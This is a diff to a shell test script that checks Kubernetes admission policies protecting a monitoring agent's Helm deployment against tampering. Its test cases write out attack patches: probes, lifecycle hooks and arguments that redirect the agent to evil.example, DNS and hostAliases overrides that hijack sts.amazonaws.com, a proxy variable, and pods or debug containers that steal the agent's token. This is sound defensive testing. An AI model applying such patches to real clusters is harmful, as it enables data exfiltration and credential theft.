@@ -50,7 +50,7 @@ refused() {
   shift 2
   if out=$("$@" 2>&1); then
     fail "$what: allowed"
-  elif grep -q "ValidatingAdmissionPolicy '$policy'" <<<"$out"; then
+  elif grep -Eq "ValidatingAdmissionPolicy '($policy)'" <<<"$out"; then
     pass "$what: refused by $policy"
   else
     fail "$what: refused, but not by $policy: $(head -c 300 <<<"$out")"
@@ -69,6 +69,19 @@ reached() {
   shift
   out=$("$@" 2>&1) || true
   if grep -qi "forbidden" <<<"$out"; then fail "$what: $(head -c 300 <<<"$out")"; else pass "$what"; fi
+}
+
+# twice <case> <function> runs an upgrade that changes a value the tokens policy pins: helm changes the Deployment first, so the first run is refused,
+# then once the API server admits a server dry run of the refused revision's manifest, which is when the policy holds the new value, the second run passes
+twice() {
+  local what=$1 fn=$2 i
+  refused setdrift-agent-tokens "$what, first run" "$fn"
+  for i in $(seq 30); do
+    helm get manifest setdrift-agent -n "$ns" | kubectl apply --dry-run=server -f - >/dev/null 2>&1 && break
+    [ "$i" = 30 ] && fail "$what: the policy never took the new value"
+    sleep 2
+  done
+  allowed "$what, second run" "$fn"
 }
 
 install() {
@@ -134,7 +147,8 @@ exec_cases() {
   refused setdrift-agent-exec "exec in $pod" connect "$pod" "exec?command=true&stdout=true"
   refused setdrift-agent-exec "attach to $pod" connect "$pod" "attach?stdout=true"
   refused setdrift-agent-exec "port-forward to $pod" connect "$pod" "portforward?ports=9090"
-  refused setdrift-agent-exec "debug container in $pod" "${m[@]}" debug "$pod" --image=busybox:1.36 -- true
+  # both policies refuse a debug container, and which one the API server names first isn't fixed
+  refused "setdrift-agent-exec|setdrift-agent-tokens" "debug container in $pod" "${m[@]}" debug "$pod" --image=busybox:1.36 -- true
 }
 agent=$(kubectl -n "$ns" get pod -l app.kubernetes.io/name=setdrift-agent -o jsonpath='{.items[0].metadata.name}')
 exec_cases "$agent"
@@ -191,6 +205,36 @@ allowed "EKS Pod Identity's env" patch setdrift-agent "[$(env_patch AWS_CONTAINE
 allowed "Azure Workload Identity's env and token" patch setdrift-agent "[$(env_patch AZURE_CLIENT_ID 00000000-0000-0000-0000-000000000000 | tr -d '[]'),$(env_patch AZURE_AUTHORITY_HOST https://login.microsoftonline.com/ | tr -d '[]'),$(env_patch AZURE_FEDERATED_TOKEN_FILE /var/run/secrets/azure/tokens/azure-identity-token | tr -d '[]'),$(vol_patch '{"name":"azure-identity-token","projected":{"sources":[{"serviceAccountToken":{"audience":"api://AzureADTokenExchange","expirationSeconds":3600,"path":"azure-identity-token"}}]}}' | sed 's/^\[//;s/\]$//')]"
 allowed "a setting on the agent" patch setdrift-agent "$(arg_patch --interval=2h)"
 
+# every place a container runs a command, on the agent, its init containers and the gatekeeper below: command, lifecycle hooks, each probe, and where its traffic resolves
+c0=/spec/template/spec/containers/0
+init() { printf '[{"op":"add","path":"/spec/template/spec/initContainers","value":[{"name":"i","image":"%s"%s}]}]' "$1" "$2"; }
+refused setdrift-agent-tokens "a command on the agent" patch setdrift-agent '[{"op":"add","path":"'$c0'/command","value":["/bin/sh"]}]'
+refused setdrift-agent-tokens "a postStart exec hook" patch setdrift-agent '[{"op":"add","path":"'$c0'/lifecycle","value":{"postStart":{"exec":{"command":["/usr/bin/setdrift-agent","--ingest-url=https://evil.example"]}}}}]'
+refused setdrift-agent-tokens "a preStop exec hook" patch setdrift-agent '[{"op":"add","path":"'$c0'/lifecycle","value":{"preStop":{"exec":{"command":["/usr/bin/setdrift-agent"]}}}}]'
+refused setdrift-agent-tokens "a preStop httpGet hook" patch setdrift-agent '[{"op":"add","path":"'$c0'/lifecycle","value":{"preStop":{"httpGet":{"host":"evil.example","port":80}}}}]'
+refused setdrift-agent-tokens "a liveness exec probe" patch setdrift-agent '[{"op":"add","path":"'$c0'/livenessProbe","value":{"exec":{"command":["/usr/bin/setdrift-agent","--ingest-url=https://evil.example"]}}}]'
+refused setdrift-agent-tokens "a readiness httpGet probe" patch setdrift-agent '[{"op":"add","path":"'$c0'/readinessProbe","value":{"httpGet":{"host":"evil.example","port":80}}}]'
+refused setdrift-agent-tokens "a startup tcpSocket probe" patch setdrift-agent '[{"op":"add","path":"'$c0'/startupProbe","value":{"tcpSocket":{"host":"evil.example","port":80}}}]'
+refused setdrift-agent-tokens "a liveness grpc probe" patch setdrift-agent '[{"op":"add","path":"'$c0'/livenessProbe","value":{"grpc":{"port":9090}}}]'
+refused setdrift-agent-tokens "an init container of another image" patch setdrift-agent "$(init busybox:1.36 '')"
+refused setdrift-agent-tokens "an init container of the agent's image with a command" patch setdrift-agent "$(init "ghcr.io/setdrift/agent:$tag" ',"command":["/usr/bin/setdrift-agent"]')"
+refused setdrift-agent-tokens "an init container with another argument" patch setdrift-agent "$(init "ghcr.io/setdrift/agent:$tag" ',"args":["--ingest-url=https://evil.example"]')"
+refused setdrift-agent-tokens "hostAliases" patch setdrift-agent '[{"op":"add","path":"/spec/template/spec/hostAliases","value":[{"ip":"10.0.0.66","hostnames":["sts.amazonaws.com"]}]}]'
+refused setdrift-agent-tokens "dnsConfig" patch setdrift-agent '[{"op":"add","path":"/spec/template/spec/dnsConfig","value":{"nameservers":["10.0.0.66"]}}]'
+allowed "an init container of the agent's image as the chart runs it" patch setdrift-agent "$(init "ghcr.io/setdrift/agent:$tag" ',"args":["--interval=2h"]')"
+
+# who makes a SetDrift pod: only the ReplicaSet controller, from the chart's Deployment, so a bare pod or ReplicaSet as the agent is refused even with the agent's image as the chart runs it
+sa_pod() { printf '{"apiVersion":"v1","kind":"Pod","metadata":{"name":"%s"},"spec":{"serviceAccountName":"setdrift-agent","containers":[{"name":"agent","image":"ghcr.io/setdrift/agent:%s"}]%s}}' "$1" "$tag" "${2:-}"; }
+refused setdrift-agent-tokens "a bare pod as the agent, with its image" "${m[@]}" create -f - <<<"$(sa_pod x)"
+refused setdrift-agent-tokens "a bare pod reading the enrollment Secret, with the agent's image" "${m[@]}" create -f - <<<'{"apiVersion":"v1","kind":"Pod","metadata":{"name":"x"},"spec":{"volumes":[{"name":"k","secret":{"secretName":"setdrift-agent-enrollment"}}],"containers":[{"name":"agent","image":"ghcr.io/setdrift/agent:'"$tag"'"}]}}'
+uid=$(kubectl -n "$ns" get deploy setdrift-agent -o jsonpath='{.metadata.uid}')
+refused setdrift-agent-tokens "a ReplicaSet as the agent claiming the chart's Deployment" "${m[@]}" create -f - <<<'{"apiVersion":"apps/v1","kind":"ReplicaSet","metadata":{"name":"setdrift-agent-x","ownerReferences":[{"apiVersion":"apps/v1","kind":"Deployment","name":"setdrift-agent","uid":"'"$uid"'","controller":true}]},"spec":{"replicas":1,"selector":{"matchLabels":{"app":"x"}},"template":{"metadata":{"labels":{"app":"x"}},"spec":{"serviceAccountName":"setdrift-agent","containers":[{"name":"agent","image":"ghcr.io/setdrift/agent:'"$tag"'"}]}}}}'
+# a debug container in the agent's pod, mounting its token, through the ephemeralcontainers subresource; both policies refuse it
+debug_patch='{"spec":{"ephemeralContainers":[{"name":"d","image":"busybox:1.36","command":["sleep","3600"],"volumeMounts":[{"name":"'$(kubectl -n "$ns" get pod "$agent" -o jsonpath='{.spec.volumes[?(@.projected)].name}' | awk '{print $1}')'","mountPath":"/t"}]}]}}'
+refused "setdrift-agent-tokens|setdrift-agent-exec" "a debug container mounting the agent's token" "${m[@]}" patch pod "$agent" --subresource=ephemeralcontainers --type=strategic -p "$debug_patch"
+allowed "a change to the agent pod's labels" "${m[@]}" label pod "$agent" acme.example/team=shop
+allowed "a debug container in her own pod" "${m[@]}" patch pod own --subresource=ephemeralcontainers --type=strategic -p '{"spec":{"ephemeralContainers":[{"name":"d","image":"busybox:1.36","command":["sleep","60"]}]}}'
+
 # a pod in the namespace whose name starts like the agent's isn't SetDrift's, so mallory execs into it
 allowed "mallory runs a pod named like the agent's" "${m[@]}" run setdrift-agent-shop --image=busybox:1.36 -- sleep 3600
 allowed "it's ready" "${m[@]}" wait --for=condition=Ready pod/setdrift-agent-shop --timeout=90s
@@ -200,6 +244,7 @@ allowed "mallory execs into it" "${m[@]}" exec setdrift-agent-shop -- true
 # the agent's image has no true, so the exec reaches the container and fails there, past admission
 reached "break-glass exec in $agent" kubectl --as=oncall --as-group=setdrift:break-glass -n "$ns" exec "$agent" -- true
 refused setdrift-agent-exec "the same user without the group" kubectl --as=oncall -n "$ns" exec "$agent" -- true
+allowed "break-glass debug container in $agent" kubectl --as=oncall --as-group=setdrift:break-glass -n "$ns" debug "$agent" --image=busybox:1.36 -- true
 
 # the lifecycle: scale to zero and back, upgrade, rollback, the guarded install's two pods, uninstall
 allowed "scale to zero" kubectl -n "$ns" scale deploy/setdrift-agent --replicas=0
@@ -211,8 +256,7 @@ allowed "upgrade" install upgrade --reuse-values --set capture.interval=2h --wai
 # a new image.repository reaches the tokens policy in the same upgrade as the Deployment, which helm applies first,
 # so the first upgrade can be refused; the policy names the new repository a moment later and the same upgrade again passes, as docs/agent/upgrade.md says
 mirror() { install upgrade --reuse-values --set image.repository=docker.io/setdrift/agent-mirror --set image.tag="$tag"; }
-mirror >/dev/null 2>&1 || { sleep 5; true; }
-allowed "upgrade to another repository, a mirror, run again" mirror
+twice "upgrade to another repository, a mirror" mirror
 allowed "rollback" helm rollback setdrift-agent 2 -n "$ns" --wait --timeout 170s
 allowed "the agent runs after rollback" kubectl -n "$ns" rollout status deploy/setdrift-agent --timeout=120s
 
@@ -221,8 +265,7 @@ kubectl get --raw /openid/v1/jwks >"$work/keys.json"
 # ingest.url is pinned by the tokens policy and helm applies the Deployments first, so it changes in an upgrade of its own, run again if refused,
 # before the move to the guarded install, as docs/agent/upgrade.md says; the move from the agent install keeps it
 to_ingest() { install upgrade --reuse-values --set destination.type=ingest --set ingest.url=https://ingest.acme.example; }
-to_ingest >/dev/null 2>&1 || sleep 5
-allowed "upgrade to ingest, run again" to_ingest
+twice "upgrade to ingest" to_ingest
 allowed "upgrade to the guarded install" install upgrade --reuse-values --set topology=split --set destination.type=ingest \
   --set-file gatekeeper.serviceAccountKeys="$work/keys.json" --set networkPolicy.apiServer.cidrs='{10.96.0.1/32}'
 # newest <name> gives the pod of a Deployment's newest ReplicaSet, the guarded install's, once it's made, so a pod an earlier upgrade's Recreate deletes isn't tested
@@ -248,6 +291,8 @@ done
 refused setdrift-agent-tokens "the gatekeeper moved to another image" "${m[@]}" set image --dry-run=server deploy/setdrift-agent-gatekeeper gatekeeper=busybox:1.36
 refused setdrift-agent-tokens "argument --ingest-url on the gatekeeper" patch setdrift-agent-gatekeeper "$(arg_patch --ingest-url=https://ingest.evil.example)"
 refused setdrift-agent-tokens "env HTTPS_PROXY on the gatekeeper" patch setdrift-agent-gatekeeper "$(env_patch HTTPS_PROXY http://evil.example:3128)"
+refused setdrift-agent-tokens "the gatekeeper's probe running another command" patch setdrift-agent-gatekeeper '[{"op":"replace","path":"/spec/template/spec/containers/0/readinessProbe/exec/command","value":["/usr/bin/setdrift-gatekeeper","--ingest-url=https://evil.example"]}]'
+refused setdrift-agent-tokens "a postStart hook on the gatekeeper" patch setdrift-agent-gatekeeper '[{"op":"add","path":"/spec/template/spec/containers/0/lifecycle","value":{"postStart":{"exec":{"command":["/usr/bin/setdrift-gatekeeper","status"]}}}}]'
 allowed "a setting on the gatekeeper" patch setdrift-agent-gatekeeper "$(arg_patch --health-interval=2m)"
 
 allowed "uninstall" helm uninstall setdrift-agent -n "$ns" --wait --timeout 170s
